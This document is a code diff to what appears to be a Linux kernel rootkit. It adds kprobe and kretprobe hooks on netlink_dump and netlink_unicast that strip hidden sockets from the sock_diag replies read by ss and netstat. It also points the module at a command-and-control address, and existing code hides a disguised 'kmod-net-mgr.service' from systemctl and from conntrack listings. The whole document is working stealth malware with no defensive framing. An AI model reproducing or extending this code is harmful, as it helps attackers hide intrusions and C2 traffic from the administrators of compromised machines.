@@ -1,4 +1,5 @@
 #include "../include/core.h"
+#include <linux/kprobes.h>
 #include "../include/hiding_directory_def.h"
 #include "../include/hiding_tcp.h"
 #include "../ftrace/hook_helper.h"
@@ -26,7 +27,7 @@ static __be32 cached_ipv4 = 0;
 
 static inline void init_cached_ip(void) {
     if (unlikely(cached_ipv4 == 0))
-        cached_ipv4 = in_aton(YOUR_SRV_IP);
+        cached_ipv4 = in_aton(nch_c2_ip());
 }
 
 static inline bool is_hidden_port(u16 port) {
@@ -473,7 +474,181 @@ notrace long tcp_hiding_filter_netlink(int protocol, unsigned char *buf, long le
     return len;
 }
 
-EXPORT_SYMBOL(tcp_hiding_filter_netlink);
+/* Dump responses reach user space through netlink_unicast(), which is
+ * already interposed for auditd. Filtering there (instead of sys_recvmsg,
+ * which cannot sleep safely in the ftrace callback) covers `ss`, `netstat
+ * -tunap` and anything else reading sock_diag directly from the kernel —
+ * no /proc/net/tcp dependency.
+ *
+ * Returns: -1 = every message was hidden (caller drops the skb),
+ *           0 = untouched, >0 = new skb length. */
+notrace int nch_filter_diag_skb(struct sk_buff *skb)
+{
+    unsigned char *pos, *out;
+    unsigned int remaining, new_len = 0;
+    bool filtered = false;
+
+    /* Never rewrite a buffer that is shared with another owner: the
+     * netlink_unicast kprobe runs on every netlink caller, and cloned skbs
+     * point at the same data as their original. Writing through them
+     * corrupts the other socket (observed as random hangs under load). */
+    if (!skb || skb_is_nonlinear(skb))
+        return 0;
+    if (skb_shared(skb) || skb_cloned(skb))
+        return 0;
+    if (skb->len < sizeof(struct nlmsghdr) || skb->len > 262144)
+        return 0;
+
+    pos = skb->data;
+    out = skb->data;
+    remaining = skb->len;
+
+    while (remaining >= sizeof(struct nlmsghdr)) {
+        struct nlmsghdr *nlh = (struct nlmsghdr *)pos;
+        bool hide = false;
+
+        if (!NLMSG_OK(nlh, remaining) || nlh->nlmsg_len < sizeof(struct nlmsghdr))
+            break;
+
+        if (nlh->nlmsg_type == SOCK_DIAG_BY_FAMILY &&
+            nlh->nlmsg_len >= NLMSG_LENGTH(1)) {
+            __u8 family = *((__u8 *)NLMSG_DATA(nlh));
+
+            if ((family == AF_INET || family == AF_INET6) &&
+                nlh->nlmsg_len >= NLMSG_LENGTH(sizeof(struct inet_diag_msg))) {
+                if (should_hide_inet_diag((struct inet_diag_msg *)NLMSG_DATA(nlh))) {
+                    hide = true;
+                    filtered = true;
+                }
+            } else if (family == AF_UNIX &&
+                       nlh->nlmsg_len >= NLMSG_LENGTH(sizeof(struct unix_diag_msg))) {
+                struct unix_diag_msg *udm = (struct unix_diag_msg *)NLMSG_DATA(nlh);
+                if (udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) {
+                    hide = true;
+                    filtered = true;
+                }
+            }
+        }
+
+        if (!hide) {
+            if (out != pos)
+                memmove(out, pos, NLMSG_ALIGN(nlh->nlmsg_len));
+            out += NLMSG_ALIGN(nlh->nlmsg_len);
+            new_len += NLMSG_ALIGN(nlh->nlmsg_len);
+        }
+
+
+        pos += NLMSG_ALIGN(nlh->nlmsg_len);
+        remaining -= NLMSG_ALIGN(nlh->nlmsg_len);
+    }
+
+
+    if (!filtered)
+        return 0;
+    if (new_len == 0)
+        return -1;
+    skb_trim(skb, new_len);
+    return (int)new_len;
+}
+
+/* Dump responses never pass netlink_unicast(): netlink_dump() queues them
+ * on the socket's receive queue via netlink_sendskb(). Filter them at
+ * kretprobe time, once the dump callback has produced the skb. The queue
+ * lock protects the walk; skbs reduced to zero length are unlinked under
+ * the lock and freed after it. */
+struct nch_nl_dump_ctx {
+    struct sock *sk;
+};
+
+static int notrace nch_nl_dump_entry(struct kretprobe_instance *ri,
+                                     struct pt_regs *regs)
+{
+    struct nch_nl_dump_ctx *c = (struct nch_nl_dump_ctx *)ri->data;
+
+    c->sk = (struct sock *)regs->di;
+    return 0;
+}
+
+/* Rewrite an all-hidden skb as an empty NLMSG_DONE: dropping it would also
+ * drop the DONE the reader waits for, and a blocking recvmsg would never
+ * return (nothing re-arms the dump). */
+static notrace void nch_skb_make_done(struct sk_buff *skb)
+{
+    struct nlmsghdr *nlh;
+    u32 seq = 0;
+
+    if (!skb || skb->len < sizeof(struct nlmsghdr))
+        return;
+    nlh = (struct nlmsghdr *)skb->data;
+    seq = nlh->nlmsg_seq;
+    if (skb->len < NLMSG_ALIGN(NLMSG_LENGTH(0)))
+        skb_put(skb, NLMSG_ALIGN(NLMSG_LENGTH(0)) - skb->len);
+    nlh->nlmsg_len = NLMSG_LENGTH(0);
+    nlh->nlmsg_type = NLMSG_DONE;
+    nlh->nlmsg_flags = NLM_F_MULTI;
+    nlh->nlmsg_seq = seq;
+    nlh->nlmsg_pid = 0;
+    skb_trim(skb, NLMSG_ALIGN(NLMSG_LENGTH(0)));
+}
+
+static struct kretprobe nch_nl_dump_rp;
+static unsigned int nch_nl_dump_missed;
+
+static int notrace nch_nl_dump_ret(struct kretprobe_instance *ri,
+                                   struct pt_regs *regs)
+{
+    struct nch_nl_dump_ctx *c = (struct nch_nl_dump_ctx *)ri->data;
+    struct sock *sk = c->sk;
+    struct sk_buff *skb;
+    unsigned long flags;
+
+    (void)regs;
+    if (!sk)
+        return 0;
+
+    if (nch_nl_dump_rp.kp.nmissed != nch_nl_dump_missed) {
+        nch_nl_dump_missed = nch_nl_dump_rp.kp.nmissed;
+        pr_warn_ratelimited("[net] netlink_dump kretprobe missed %u\n",
+                            nch_nl_dump_missed);
+    }
+
+    spin_lock_irqsave(&sk->sk_receive_queue.lock, flags);
+    skb_queue_walk(&sk->sk_receive_queue, skb) {
+        if (nch_filter_diag_skb(skb) < 0)
+            nch_skb_make_done(skb);
+    }
+    spin_unlock_irqrestore(&sk->sk_receive_queue.lock, flags);
+    return 0;
+}
+
+static struct kretprobe nch_nl_dump_rp = {
+    .handler       = nch_nl_dump_ret,
+    .entry_handler = nch_nl_dump_entry,
+    .data_size     = sizeof(struct nch_nl_dump_ctx),
+    .maxactive     = 256,
+    .kp            = { .symbol_name = "netlink_dump" },
+};
+static bool nch_nl_dump_rp_on;
+
+/* F3: single-socket sock_diag queries (ss -t dst <ip>) are replied to via
+ * netlink_unicast, not the dump path. A plain kprobe pre-handler rewrites
+ * that skb in place, with no sleeping and no allocation. */
+static int notrace nch_nl_uni_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct sk_buff *skb = (struct sk_buff *)regs->si;
+
+    (void)p;
+    if (skb && nch_filter_diag_skb(skb) < 0)
+        nch_skb_make_done(skb);
+    return 0;
+}
+
+static struct kprobe nch_nl_uni_kp = {
+    .symbol_name = "netlink_unicast",
+    .pre_handler = nch_nl_uni_pre,
+};
+static bool nch_nl_uni_on;
+
 
 /* F15: D-Bus message filter — blank "kmod-net-mgr.service" strings in
  * received D-Bus messages so systemctl list-units cannot reveal the service.
@@ -518,7 +693,6 @@ notrace bool nch_filter_dbus_msg(unsigned char *kbuf, long len)
     }
     return found;
 }
-EXPORT_SYMBOL(nch_filter_dbus_msg);
 
 /* v6.15 (critic finding): conntrack -L was unfiltered. The dump callback
  * is ctnetlink_dump_table(skb, cb) (returns bytes added to skb, error if
@@ -839,10 +1013,27 @@ notrace int hiding_tcp_init(void)
      * ctnetlink_dump_table, 6.4+ lacks tcp4_seq_show). Partial install is
      * fine — the rest of the toolkit must still come up. */
     fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+
+    /* Non-fatal: /proc/net/tcp hiding still works if these fail. */
+    if (register_kretprobe(&nch_nl_dump_rp) == 0)
+        nch_nl_dump_rp_on = true;
+    if (register_kprobe(&nch_nl_uni_kp) == 0)
+        nch_nl_uni_on = true;
     return 0;
 }
 
 notrace void hiding_tcp_exit(void)
 {
+    if (nch_nl_dump_rp_on) {
+        unregister_kretprobe(&nch_nl_dump_rp);
+        if (nch_nl_dump_rp.nmissed)
+            pr_warn("[net] netlink_dump kretprobe missed %u\n",
+                    nch_nl_dump_rp.nmissed);
+        nch_nl_dump_rp_on = false;
+    }
+    if (nch_nl_uni_on) {
+        unregister_kprobe(&nch_nl_uni_kp);
+        nch_nl_uni_on = false;
+    }
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
